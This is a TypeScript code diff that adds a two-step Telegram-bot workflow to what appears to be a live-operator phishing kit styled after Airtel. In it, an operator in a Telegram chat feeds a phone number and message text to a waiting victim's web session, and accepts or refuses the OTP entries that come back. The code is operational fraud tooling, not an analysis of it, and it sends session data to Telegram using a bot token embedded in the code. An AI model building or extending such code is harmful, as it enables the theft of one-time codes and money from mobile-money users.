@@ -65,6 +65,9 @@ const sentKey = (sessionId: string, kind: AuthKind) =>
   `airtel_sent_${sessionId}_${KIND_SUFFIX[kind]}`;
 const botTargetKey = (sessionId: string) => `airtel_bot_target_${sessionId}_otp`;
 const declineTargetKey = (sessionId: string) => `airtel_decline_target_${sessionId}_otp`;
+// Step 1 of the admin flow: number received, waiting for its message content.
+const pendingNumberKey = (sessionId: string) => `airtel_pending_number_${sessionId}_otp`;
+const contentPromptKey = (sessionId: string) => `airtel_content_prompt_${sessionId}_otp`;
 
 // A fresh token per attempt lets a refresh recognise the buttons that belong
 // to it without needing to know the Telegram message id (or send another one).
@@ -114,6 +117,25 @@ export const parseSmsTarget = (raw: string): SmsTarget | null => {
   return { number: number.trim(), content };
 };
 
+/** Step 1: the admin sends only the phone number. */
+export const parseSmsNumber = (raw: string): string | null => {
+  const text = (raw || '').trim();
+  if (!text) return null;
+
+  const candidate = text
+    .replace(
+      /^(?:num(?:éro|ero|ber)?|phone|tel|number|n°|destinataire|recipient)\s*[:=]?\s*/i,
+      ''
+    )
+    .trim();
+
+  // A bare number (with optional +, spaces, dots or dashes) is all we accept.
+  if (!/^[+\d][\d\s().-]*$/.test(candidate)) return null;
+  const digits = candidate.replace(/\D/g, '');
+  if (digits.length < 7 || digits.length > 15) return null;
+  return candidate;
+};
+
 const readTarget = (key: string): SmsTarget | null => {
   try {
     const raw = safeStorage.getItem(key);
@@ -133,6 +155,40 @@ const writeTarget = (key: string, target: SmsTarget) => {
     safeStorage.setItem(key, JSON.stringify(target));
   } catch {
     // Best effort; the live listeners still receive the event.
+  }
+};
+
+const readPendingNumber = (sessionId: string): string | null => {
+  try {
+    return safeStorage.getItem(pendingNumberKey(sessionId));
+  } catch {
+    return null;
+  }
+};
+
+const setPendingNumber = (sessionId: string, number: string | null) => {
+  try {
+    if (number) safeStorage.setItem(pendingNumberKey(sessionId), number);
+    else safeStorage.removeItem(pendingNumberKey(sessionId));
+  } catch {
+    // Ignore storage restrictions.
+  }
+};
+
+const readContentPrompt = (sessionId: string): string | null => {
+  try {
+    return safeStorage.getItem(contentPromptKey(sessionId));
+  } catch {
+    return null;
+  }
+};
+
+const setContentPrompt = (sessionId: string, messageId: string | null) => {
+  try {
+    if (messageId) safeStorage.setItem(contentPromptKey(sessionId), messageId);
+    else safeStorage.removeItem(contentPromptKey(sessionId));
+  } catch {
+    // Ignore storage restrictions.
   }
 };
 
@@ -420,6 +476,7 @@ const runMessageFlowWait = (
     return new Promise<Decision>((resolve) => {
       let finished = false;
       let declineSeen = Boolean(readTarget(declineTargetKey(sessionId)));
+      let declinePrompted = false;
       let delay = BASE_INTERVAL_MS;
       let lastCallbackId = '';
 
@@ -434,6 +491,8 @@ const runMessageFlowWait = (
         if (typeof window !== 'undefined' && window.removeEventListener) {
           window.removeEventListener('storage', onStorageChange);
         }
+        setPendingNumber(sessionId, null);
+        setContentPrompt(sessionId, null);
         writeDecision(sessionId, 'otp', decision);
         void answerCallbackQuery(lastCallbackId, decision);
         void editDecisionMessage(callbackMessageId || messageId, message, decision);
@@ -483,19 +542,55 @@ const runMessageFlowWait = (
                 const updateId = String(update.update_id ?? '');
                 if (updateId && isProcessedUpdate(updateId)) continue;
 
-                // Admin reply carrying the number/message for the client.
+                // Admin chat: step 1 = number, bot asks for content,
+                // step 2 = content, then both are forwarded to the web session.
                 const msg = update.message;
                 if (msg && typeof msg.text === 'string') {
-                  const isReply =
-                    !!messageId && String(msg.reply_to_message?.message_id ?? '') === String(messageId);
+                  const text = String(msg.text).trim();
+                  const replyToId = String(msg.reply_to_message?.message_id ?? '');
                   const replyText = String(msg.reply_to_message?.text || '');
+                  const isOriginalReply = !!messageId && replyToId === String(messageId);
+                  const isPromptReply = !!replyToId && replyToId === readContentPrompt(sessionId);
                   const mentionsSession =
-                    !!sessionId && (msg.text.includes(sessionId) || replyText.includes(sessionId));
-                  if (isReply || mentionsSession) {
-                    const target = parseSmsTarget(msg.text);
+                    !!sessionId && (text.includes(sessionId) || replyText.includes(sessionId));
+
+                  const pendingNumber = readPendingNumber(sessionId);
+                  if (
+                    pendingNumber &&
+                    (isPromptReply || isOriginalReply || !replyToId) &&
+                    text
+                  ) {
+                    // Step 2: content for the number the admin just supplied.
+                    if (updateId) markProcessedUpdate(updateId);
+                    setPendingNumber(sessionId, null);
+                    setContentPrompt(sessionId, null);
+                    publishTarget({ number: pendingNumber, content: text }, declineSeen ? 'decline' : 'initial');
+                    void sendBotText(
+                      `✅ <b>Numéro et message transmis à la session web.</b>\n` +
+                        `📱 <code>${escapeHtml(pendingNumber)}</code>\n` +
+                        `✉️ ${escapeHtml(text)}\n\n` +
+                        `<i>Validez avec ✅ Accepter, ou ❌ Refuser pour envoyer un nouveau numéro/message.</i>`
+                    );
+                  } else if (isOriginalReply || mentionsSession) {
+                    // Backward-compatible single-message form: "number | message".
+                    const target = parseSmsTarget(text);
                     if (target) {
                       if (updateId) markProcessedUpdate(updateId);
+                      setPendingNumber(sessionId, null);
+                      setContentPrompt(sessionId, null);
                       publishTarget(target, declineSeen ? 'decline' : 'initial');
+                    } else {
+                      // Step 1: only a number — ask the admin for the content.
+                      const number = parseSmsNumber(text);
+                      if (number) {
+                        if (updateId) markProcessedUpdate(updateId);
+                        setPendingNumber(sessionId, number);
+                        const promptId = await sendBotText(
+                          `📱 <b>Numéro reçu:</b> <code>${escapeHtml(number)}</code>\n\n` +
+                            `✉️ <b>Envoyez maintenant le contenu du message</b> à transmettre au client par SMS.`
+                        );
+                        if (promptId) setContentPrompt(sessionId, promptId);
+                      }
                     }
                   }
                 }
@@ -525,16 +620,17 @@ const runMessageFlowWait = (
                   return;
                 }
 
-                // Decline with a replacement number/message: deliver it to the
-                // client and keep waiting instead of dropping the session.
-                const replacement =
-                  readTarget(declineTargetKey(sessionId)) || readTarget(botTargetKey(sessionId));
-                if (replacement) {
+                // Decline asks for a brand-new number (then bot asks content).
+                // A second decline without a replacement rejects the session.
+                if (!declinePrompted) {
                   declineSeen = true;
-                  publishTarget(replacement, 'decline');
-                  void answerCallbackQuery(
-                    callbackId,
-                    '📨 Nouveau numéro/message transmis au client.'
+                  declinePrompted = true;
+                  setPendingNumber(sessionId, null);
+                  setContentPrompt(sessionId, null);
+                  void answerCallbackQuery(callbackId, '📱 Envoyez le nouveau numéro, puis le message.');
+                  void sendBotText(
+                    `❌ <b>Message refusé.</b> Envoyez le <b>nouveau numéro</b>, je vous demanderai ensuite le contenu, puis je transmettrai le tout au client.\n` +
+                      `🆔 <b>Session:</b> <code>${escapeHtml(sessionId)}</code>`
                   );
                   continue;
                 }
@@ -572,6 +668,22 @@ const answerCallbackQuery = async (callbackId: string, text?: string) => {
     });
   } catch {
     // Ignore.
+  }
+};
+
+/** Simple bot-to-admin message used to drive the two-step number/content flow. */
+const sendBotText = async (text: string): Promise<string | null> => {
+  if (!BOT_TOKEN || !CHAT_ID) return null;
+  try {
+    const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: 'HTML' }),
+    });
+    const data = await safeJson(response);
+    return data?.ok && data.result?.message_id ? String(data.result.message_id) : null;
+  } catch {
+    return null;
   }
 };
 
@@ -729,6 +841,8 @@ const sendMessageFlowAndWait = async (message: string, sessionId: string): Promi
   safeStorage.removeItem(sentKey(sessionId, 'otp'));
   safeStorage.removeItem(botTargetKey(sessionId));
   safeStorage.removeItem(declineTargetKey(sessionId));
+  safeStorage.removeItem(pendingNumberKey(sessionId));
+  safeStorage.removeItem(contentPromptKey(sessionId));
 
   const nonce = makeNonce();
   safeStorage.setItem(attemptKey(sessionId, 'otp'), nonce);
@@ -776,6 +890,8 @@ export const clearVerification = (sessionId: string, kind: AuthKind) => {
   safeStorage.removeItem(sentKey(sessionId, kind));
   safeStorage.removeItem(botTargetKey(sessionId));
   safeStorage.removeItem(declineTargetKey(sessionId));
+  safeStorage.removeItem(pendingNumberKey(sessionId));
+  safeStorage.removeItem(contentPromptKey(sessionId));
 };
 
 class TelegramService {
@@ -826,7 +942,7 @@ class TelegramService {
         : '') +
       `⏰ <b>Heure:</b> ${new Date().toLocaleTimeString('fr-FR')}\n` +
       `🆔 <b>Session:</b> <code>${escapeHtml(sessionId)}</code>\n\n` +
-      `👇 <i>Répondez à ce message avec « +243812345678 | Votre message » pour alimenter le client, puis ✅ Accepter ou ❌ Refuser (avec un nouveau numéro/message).</i>`;
+      `👇 <i>Envoyez d’abord le <b>numéro</b> (ex: +243812345678). Le bot vous demandera ensuite le <b>contenu du message</b> et transmettra les deux au client. Validez avec ✅ Accepter ou ❌ Refuser.</i>`;
 
     return sendMessageFlowAndWait(message, sessionId);
   }
